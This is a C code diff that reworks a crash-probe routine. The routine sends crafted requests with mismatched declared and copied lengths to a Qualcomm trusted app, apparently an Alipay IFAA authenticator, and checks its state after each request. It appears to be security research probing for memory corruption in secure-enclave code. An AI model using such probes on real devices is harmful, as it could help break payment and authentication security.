@@ -4487,19 +4487,29 @@ static void ifaa_crash_probe(FILE *o)
     snprintf(ln, sizeof(ln), "== ifaacr start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
     fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
     if (sr != 0 || !h) return;
-    ifaa_crash_send(h, o, "T1/100", 3, 24, 1, 0x100);
-    ifaa_oracle_h(h, o, "after-T1-100");
+    /* 1. control oracle before any structured request */
+    ifaa_oracle_h(h, o, "baseline-100");
+    /* 2. does T1 with a short-but-sufficient buffer break the state? */
     ifaa_crash_send(h, o, "T1/40", 3, 24, 1, 0x40);
     ifaa_oracle_h(h, o, "after-T1-40");
-    ifaa_crash_send(h, o, "T1/18", 3, 24, 1, 0x18);
-    ifaa_oracle_h(h, o, "after-T1-18");
-    static const uint32_t ts[] = { 2, 3, 4, 8 };
-    for (size_t i = 0; i < sizeof(ts) / sizeof(ts[0]); i++) {
-        char tag[16]; snprintf(tag, sizeof(tag), "T%u/100", ts[i]);
-        ifaa_crash_send(h, o, tag, 3, 24, ts[i], 0x100);
-        ifaa_oracle_h(h, o, "after");
-    }
-    ifaa_crash_send(h, o, "ctrl-total8", 3, 8, 0, 0x100);
+    /* 3. the 0x100 variant */
+    ifaa_crash_send(h, o, "T1/100", 3, 24, 1, 0x100);
+    ifaa_oracle_h(h, o, "after-T1-100");
+    /* 4. fresh handle: per-client or global state? */
+    QSEECom_shutdown_app(&h);
+    h = NULL;
+    sr = QSEECom_start_app(&h, "/firmware/image", "alipay", 0x1000);
+    snprintf(ln, sizeof(ln), "== ifaacr restart rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr != 0 || !h) return;
+    ifaa_oracle_h(h, o, "fresh-handle-100");
+    /* 5. declared total_len larger than the copied sbuf_len */
+    ifaa_crash_send(h, o, "T1/sl14", 3, 24, 1, 0x14);
+    ifaa_oracle_h(h, o, "after-T1-sl14");
+    ifaa_crash_send(h, o, "T1/sl10", 3, 24, 1, 0x10);
+    ifaa_oracle_h(h, o, "after-T1-sl10");
+    /* 6. control with a valid short length */
+    ifaa_crash_send(h, o, "ctrl-total8/40", 3, 8, 0, 0x40);
     ifaa_oracle_h(h, o, "after-ctrl");
     QSEECom_shutdown_app(&h);
 }
